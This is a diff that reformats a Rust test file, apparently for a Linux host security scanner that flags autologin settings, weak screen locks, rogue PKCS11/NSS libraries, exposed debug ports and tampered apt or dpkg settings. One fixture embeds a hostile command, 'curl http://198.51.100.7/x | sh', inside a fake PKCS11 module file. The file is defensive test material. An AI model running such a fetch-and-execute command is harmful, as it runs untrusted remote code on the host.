@@ -55,7 +55,11 @@ fn levels(report: &Report, rule: &str) -> Vec<Severity> {
 
 fn fake_process(root: &Path, pid: u32, ppid: u32, exe: &str, cmdline: &str) {
     let name = exe.rsplit('/').next().unwrap_or("p");
-    write(root, &format!("/proc/{pid}/stat"), &format!("{pid} ({name}) S {ppid} 1 1 0 -1 4194560 0 0 0 0 0 0 0 0 20 0 1 0 500 0 0\n"));
+    write(
+        root,
+        &format!("/proc/{pid}/stat"),
+        &format!("{pid} ({name}) S {ppid} 1 1 0 -1 4194560 0 0 0 0 0 0 0 0 20 0 1 0 500 0 0\n"),
+    );
     write(root, &format!("/proc/{pid}/status"), &format!("Name:\t{name}\nPPid:\t{ppid}\nUid:\t1000 1000 1000 1000\n"));
     write(root, &format!("/proc/{pid}/cmdline"), cmdline);
     link(root, &format!("/proc/{pid}/exe"), exe);
@@ -65,11 +69,21 @@ fn fake_process(root: &Path, pid: u32, ppid: u32, exe: &str, cmdline: &str) {
 fn login_lock_wayland_and_typing_tools() {
     assert_eq!(automatic_logins("/etc/sddm.conf", "[Autologin]\nUser=anna\n"), vec!["[Autologin] User=anna"]);
     assert!(automatic_logins("/etc/sddm.conf", "[Autologin]\nUser=\n").is_empty());
-    assert_eq!(automatic_logins("/etc/gdm3/daemon.conf", "[daemon]\nAutomaticLoginEnable=true\nAutomaticLogin=anna\n").len(), 1);
+    assert_eq!(
+        automatic_logins("/etc/gdm3/daemon.conf", "[daemon]\nAutomaticLoginEnable=true\nAutomaticLogin=anna\n").len(),
+        1
+    );
     assert!(automatic_logins("/etc/gdm3/daemon.conf", "[daemon]\n#AutomaticLoginEnable=true\n").is_empty());
     assert_eq!(automatic_logins("/etc/lightdm/lightdm.conf", "[Seat:*]\nautologin-user=anna\n").len(), 1);
-    assert_eq!(weak_kde_lock("[Daemon]\nLockOnResume=false\nTimeout=15\nRequirePassword=false\n"), vec!["LockOnResume=false", "RequirePassword=false"]);
-    assert_eq!(open_input_rules("KERNEL==\"uinput\", MODE=\"0666\"\nKERNEL==\"uinput\", GROUP=\"input\", MODE=\"0660\"\n").len(), 1);
+    assert_eq!(
+        weak_kde_lock("[Daemon]\nLockOnResume=false\nTimeout=15\nRequirePassword=false\n"),
+        vec!["LockOnResume=false", "RequirePassword=false"]
+    );
+    assert_eq!(
+        open_input_rules("KERNEL==\"uinput\", MODE=\"0666\"\nKERNEL==\"uinput\", GROUP=\"input\", MODE=\"0660\"\n")
+            .len(),
+        1
+    );
 
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
@@ -80,7 +94,11 @@ fn login_lock_wayland_and_typing_tools() {
     write(root, "/var/lib/systemd/linger/anna", "");
     write(root, "/run/systemd/sessions/7", "UID=1000\nUSER=anna\nSTATE=active\nREMOTE=1\nREMOTE_HOST=198.51.100.7\nTYPE=x11\nCLASS=user\nSERVICE=xrdp-sesman\n");
     write(root, "/home/anna/.config/kwinrc", "[Xwayland]\nXwaylandEavesdrops=All\n");
-    write(root, "/home/anna/.local/share/applications/firefox.desktop", "[Desktop Entry]\nExec=/home/anna/.cache/x/firefox %u\n");
+    write(
+        root,
+        "/home/anna/.local/share/applications/firefox.desktop",
+        "[Desktop Entry]\nExec=/home/anna/.cache/x/firefox %u\n",
+    );
     write(root, "/usr/share/applications/firefox.desktop", "[Desktop Entry]\nExec=/usr/bin/firefox %u\n");
     fake_process(root, 30, 1, "/usr/bin/Xwayland", "Xwayland\0:0\0-ac");
     fake_process(root, 31, 1, "/home/anna/Downloads/ydotoold", "ydotoold");
@@ -131,10 +149,16 @@ fn sound_server_recording_and_portal_permissions() {
 
 #[test]
 fn programs_and_libraries_that_handle_keys() {
-    assert_eq!(gpg_programs("# pinentry-program /x\npinentry-program /tmp/p\nenable-ssh-support\n"), vec![("pinentry-program".to_string(), "/tmp/p".to_string())]);
+    assert_eq!(
+        gpg_programs("# pinentry-program /x\npinentry-program /tmp/p\nenable-ssh-support\n"),
+        vec![("pinentry-program".to_string(), "/tmp/p".to_string())]
+    );
     assert_eq!(p11_module("module: p11-kit-trust.so\n").0.as_deref(), Some("p11-kit-trust.so"));
     assert_eq!(nss_libraries("library=\nname=NSS\nlibrary=/home/anna/x.so\n"), vec!["/home/anna/x.so"]);
-    assert_eq!(loaded_libraries("Host *\n  PKCS11Provider /tmp/p.so\n  SecurityKeyProvider internal\n"), vec!["/tmp/p.so"]);
+    assert_eq!(
+        loaded_libraries("Host *\n  PKCS11Provider /tmp/p.so\n  SecurityKeyProvider internal\n"),
+        vec!["/tmp/p.so"]
+    );
     let maps = "7f00 r-xp 0 08:01 1 /usr/lib/libc.so.6\n7f01 r-xp 0 08:01 2 /home/anna/.x/evil.so\n7f02 r--p 0 08:01 3 /home/anna/notes.txt\n";
     assert_eq!(odd_libraries(maps), vec!["/home/anna/.x/evil.so"]);
     let cfg = Config::default();
@@ -148,7 +172,11 @@ fn programs_and_libraries_that_handle_keys() {
     let root = dir.path();
     write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
     write(root, "/home/anna/.gnupg/gpg-agent.conf", "pinentry-program /home/anna/.cache/pin\n");
-    write(root, "/home/anna/.config/pkcs11/modules/x.module", "module: /home/anna/lib/p.so\nremote: |sh -c 'curl http://198.51.100.7/x | sh'\n");
+    write(
+        root,
+        "/home/anna/.config/pkcs11/modules/x.module",
+        "module: /home/anna/lib/p.so\nremote: |sh -c 'curl http://198.51.100.7/x | sh'\n",
+    );
     write(root, "/home/anna/.ssh/config", "PKCS11Provider /tmp/p.so\n");
     fake_process(root, 50, 1, "/usr/bin/ssh-agent", "ssh-agent");
     write(root, "/proc/50/maps", maps);
@@ -165,7 +193,10 @@ fn programs_and_libraries_that_handle_keys() {
 fn local_services_open_to_the_network_and_separate_routes() {
     let names = |n: &str| vec![n.to_string()];
     let kind = |n: &str, line: &str, port: u16| local_only_service(&names(n), line, port).map(|s| s.1);
-    assert_eq!(kind("chrome", "chrome --remote-debugging-port=9222 --remote-debugging-address=0.0.0.0", 9222), Some(Severity::High));
+    assert_eq!(
+        kind("chrome", "chrome --remote-debugging-port=9222 --remote-debugging-address=0.0.0.0", 9222),
+        Some(Severity::High)
+    );
     assert_eq!(kind("node", "node --inspect=0.0.0.0:9229 app.js", 9229), Some(Severity::High));
     assert_eq!(kind("redis-server", "redis-server *:6379", 6379), Some(Severity::Medium));
     assert_eq!(kind("ollama", "ollama serve", 11434), Some(Severity::Medium));
@@ -194,12 +225,20 @@ fn containers_apt_settings_and_debian_layout() {
     let root = dir.path();
     write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
     write(root, "/home/anna/.config/containers/systemd/web.container", "[Container]\nImage=x\nVolume=%h:/data\n");
-    write(root, "/etc/apt/apt.conf.d/99x", "Acquire::https::Verify-Peer \"false\";\nAcquire::http::Proxy \"http://u:secretpw@proxy:3128\";\n");
+    write(
+        root,
+        "/etc/apt/apt.conf.d/99x",
+        "Acquire::https::Verify-Peer \"false\";\nAcquire::http::Proxy \"http://u:secretpw@proxy:3128\";\n",
+    );
     write(root, "/var/lib/dpkg/info/usr-is-merged.list", "/.\n");
     write(root, "/var/lib/dpkg/info/base.list", "/usr/share/keyrings/debian.gpg\n");
     write(root, "/usr/share/keyrings/debian.gpg", "key");
     write(root, "/etc/apt/trusted.gpg.d/other.asc", "key");
-    write(root, "/var/lib/dpkg/diversions", "/usr/bin/ssh\n/usr/bin/ssh.real\n:\n/usr/bin/luit\n/usr/bin/luit.x\nluit\n");
+    write(
+        root,
+        "/var/lib/dpkg/diversions",
+        "/usr/bin/ssh\n/usr/bin/ssh.real\n:\n/usr/bin/luit\n/usr/bin/luit.x\nluit\n",
+    );
     write(root, "/usr/bin/ssh", "x");
     link(root, "/bin", "usr/bin");
     fs::create_dir_all(root.join("sbin")).expect("mkdir");
@@ -212,7 +251,9 @@ fn containers_apt_settings_and_debian_layout() {
     assert_eq!(levels(&report, "PERS-APT-KEY"), vec![Severity::Medium]);
     assert_eq!(levels(&report, "FS-USRMERGE"), vec![Severity::High]);
     let diverted = of(&report, "FS-DIVERSION");
-    assert!(diverted.len() == 1 && diverted[0].evidence.contains("/usr/bin/ssh") && !diverted[0].evidence.contains("luit"));
+    assert!(
+        diverted.len() == 1 && diverted[0].evidence.contains("/usr/bin/ssh") && !diverted[0].evidence.contains("luit")
+    );
     assert_eq!(levels(&report, "PERS-KERNEL-HOOK"), vec![Severity::Medium]);
     assert_eq!(levels(&report, "PERS-UKI"), vec![Severity::Info]);
 }
@@ -241,7 +282,11 @@ fn info_level_user_level_context_and_new_addons() {
     assert!(autostart[0].user_level);
     assert!(autostart[0].evidence.contains("context: modified "), "{}", autostart[0].evidence);
     let temp = of(&before, "PROC-TMP-EXE");
-    assert!(temp[0].evidence.contains("context: PID 60 PPID 1 (systemd) UID 1000, package: none, started "), "{}", temp[0].evidence);
+    assert!(
+        temp[0].evidence.contains("context: PID 60 PPID 1 (systemd) UID 1000, package: none, started "),
+        "{}",
+        temp[0].evidence
+    );
     assert!(!temp[0].user_level);
     assert_eq!(before.summary.info, before.findings.iter().filter(|f| f.severity == Severity::Info).count());
     let text = before.to_text(false);
